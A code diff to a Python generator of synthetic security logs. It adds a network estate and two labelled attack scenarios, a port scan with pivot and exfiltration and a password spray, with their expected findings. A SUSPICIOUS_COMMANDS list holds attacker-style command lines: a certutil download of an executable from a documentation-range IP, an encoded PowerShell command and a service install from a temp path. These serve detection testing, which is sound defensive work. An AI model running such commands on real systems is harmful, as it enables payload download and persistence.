@@ -101,7 +101,40 @@ IDENTITY = SystemSpec(
     departments=tuple(DEPARTMENTS), pool_fraction=1.0, weekday_active=0.0, weekend_active=0.0,
     actions=(ActionMix("Authenticate", "Logon", 1.0, "Object", ()),))
 
-FEED_DELAY_MEDIAN_S = {"FEED-APPS": 40.0, "FEED-IDP": 20.0}
+# --- Network and endpoint estate (the cyber-security view) -------------------------------------------------------
+# Workstations talk to a small set of servers on well-known ports. A scan is a workstation touching many ports or
+# many hosts, which is invisible as a volume change but obvious as a distinct count per source.
+
+WORKSTATIONS = tuple(f"wks-{n:04d}" for n in range(401, 431))             # 30 workstations
+SERVERS = {                                                                # host -> (system, ports normally used)
+    "srv-fin-01": ("Payroll", (443, 1433)),
+    "srv-file-01": ("Document Store", (445, 443)),
+    "srv-web-01": ("Reporting", (443, 8443)),
+    "srv-hr-01": ("HR Portal", (443,)),
+    "srv-tkt-01": ("Ticketing", (443, 8080)),
+    "srv-dc-01": ("Identity", (389, 636, 88, 445)),
+}
+SUBNET_HOSTS = tuple(f"10.30.0.{n}" for n in range(10, 60))                # a /24 a scanner can sweep
+FIREWALL = SystemSpec(
+    name="Firewall", feed="FEED-NET", generator="perimeter-fw", hosts=("fw-edge-01",), site="Manchester",
+    departments=("IT",), pool_fraction=0.0, weekday_active=0.0, weekend_active=0.0, actions=())
+ENDPOINT = SystemSpec(
+    name="Endpoint Protection", feed="FEED-NET", generator="edr-agent", hosts=("edr-collector-01",),
+    site="Manchester", departments=("IT",), pool_fraction=0.0, weekday_active=0.0, weekend_active=0.0, actions=())
+# OS-level audit (process execution, service installs) is its own system, so server activity does not mix a second
+# feed into the business systems the servers host.
+OS_AUDIT = SystemSpec(
+    name="Server OS Audit", feed="FEED-NET", generator="os-audit", hosts=tuple(SERVERS), site="Manchester",
+    departments=("IT",), pool_fraction=0.0, weekday_active=0.0, weekend_active=0.0, actions=())
+EXTERNAL_IP = "203.0.113.77"                                               # documentation range: never real
+EXFIL_IP = "203.0.113.200"                                                 # a different address: separate infrastructure
+
+# Commands ordinary administration uses on servers, and ones that almost never appear.
+ROUTINE_COMMANDS = ("ping", "ipconfig", "nslookup", "tasklist", "systeminfo")
+SUSPICIOUS_COMMANDS = (("whoami", "/all"), ("net", "user /domain"), ("certutil", "-urlcache -f http://203.0.113.77/a.exe"),
+                       ("powershell", "-enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA"), ("sc", "create updsvc binPath= C:\\\\Temp\\\\a.exe"))
+
+FEED_DELAY_MEDIAN_S = {"FEED-APPS": 40.0, "FEED-IDP": 20.0, "FEED-NET": 30.0}
 
 
 @dataclass(frozen=True)
@@ -174,4 +207,26 @@ def stories(weeks: int = DEFAULT_WEEKS) -> list[Story]:
                    "announced. Concerning: possible account misuse or data exfiltration."),
             expected_finding={"entity_dim": "user", "entity": "u0117", "action": "Export", "measure": "count"},
             related=('u0117',)),
+        Story(
+            key="scan_and_pivot",
+            title="Port scan from a workstation, then a successful logon and suspicious OS activity on a finance server",
+            start=week_day(last, 3, 21, 40), end=week_day(last, 3, 22, 40),
+            truth=("On the Thursday evening wks-0412 probed about 600 ports on srv-fin-01 (mostly denied by the "
+                   "firewall) and swept port 445 across 40 hosts in 10.30.0.0/24. At 22:06 svc-backup failed to log "
+                   "on three times to srv-fin-01 from wks-0412 and then succeeded, elevated privilege, ran whoami, "
+                   "net user, certutil and an encoded powershell command, installed a service and sent 4 GB to "
+                   "203.0.113.77. An IDS alert reached the log 20 minutes late. This is a compromise, not routine."),
+            expected_finding={"entity_dim": "host", "entity": "wks-0412", "action": "Network",
+                              "measure": "distinct_port"},
+            related=("wks-0412", "srv-fin-01", "svc-backup", "203.0.113.77")),
+        Story(
+            key="password_spray",
+            title="Password spraying against many accounts, then one success from somewhere new",
+            start=week_day(last, 2, 3, 0), end=week_day(last, 2, 3, 30),
+            truth=("203.0.113.77 tried a few passwords against 25 accounts between 03:00 and 03:15 on the "
+                   "Wednesday, almost all failing. One account, u0233, then logged on successfully from that address - "
+                   "an address never seen for them - and exported documents. Spraying followed by a success is an "
+                   "account compromise."),
+            expected_finding={"entity_dim": "user", "entity": "u0233", "action": "Authenticate", "measure": "count"},
+            related=("u0233", "203.0.113.77")),
     ]
